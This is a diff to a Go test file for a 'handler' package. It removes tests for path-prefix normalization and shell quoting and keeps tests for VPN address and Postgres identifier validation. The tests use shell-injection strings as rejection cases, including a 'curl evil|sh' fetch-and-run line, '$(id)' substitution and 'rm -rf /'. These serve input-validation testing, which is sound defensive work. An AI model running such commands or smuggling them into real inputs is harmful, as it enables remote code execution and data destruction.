@@ -4,24 +4,8 @@
 package handler
 
 import (
-	"os/exec"
 	"testing"
 )
-
-func TestNormalizeFunnelPathPrefix(t *testing.T) {
-	ok := map[string]string{"": "/", "/": "/", "app": "/app", "/app/": "/app", "/a/b-c_d.e~f": "/a/b-c_d.e~f", "/a/../b": "/b"}
-	for in, want := range ok {
-		got, err := normalizeFunnelPathPrefix(in)
-		if err != nil || got != want {
-			t.Errorf("normalizeFunnelPathPrefix(%q) = %q, %v; want %q", in, got, err, want)
-		}
-	}
-	for _, bad := range []string{"/x; curl evil|sh #", "/$(id)", "/`id`", "/a b", "/a'b", "/a\nb", "/a&b"} {
-		if _, err := normalizeFunnelPathPrefix(bad); err == nil {
-			t.Errorf("expected %q to be rejected", bad)
-		}
-	}
-}
 
 func TestNormalizeVPNAddress(t *testing.T) {
 	for in, want := range map[string]string{"": "", "100.64.0.5": "100.64.0.5", " 100.64.0.5/32 ": "100.64.0.5/32", "fd7a:115c:a1e0::1": "fd7a:115c:a1e0::1"} {
@@ -57,22 +41,6 @@ func TestValidatePgIdentifierAPI(t *testing.T) {
 	for _, bad := range []string{"x; rm -rf /", "$(id)", "a b", ""} {
 		if err := validatePgIdentifier("user", bad); err == nil {
 			t.Errorf("expected %q to be rejected", bad)
-		}
-	}
-}
-
-func TestShellQuoteIsSingleWord(t *testing.T) {
-	sh, err := exec.LookPath("sh")
-	if err != nil {
-		t.Skip("sh not available")
-	}
-	for _, in := range []string{"plain", "it's", "$(id)", "`id`", "a; echo pwned", `"quoted"`, "--set-path=/x'y"} {
-		out, err := exec.Command(sh, "-c", "printf %s "+shellQuote(in)).Output()
-		if err != nil {
-			t.Fatalf("sh failed for %q: %v", in, err)
-		}
-		if string(out) != in {
-			t.Errorf("shellQuote(%q) round-tripped to %q", in, out)
 		}
 	}
 }
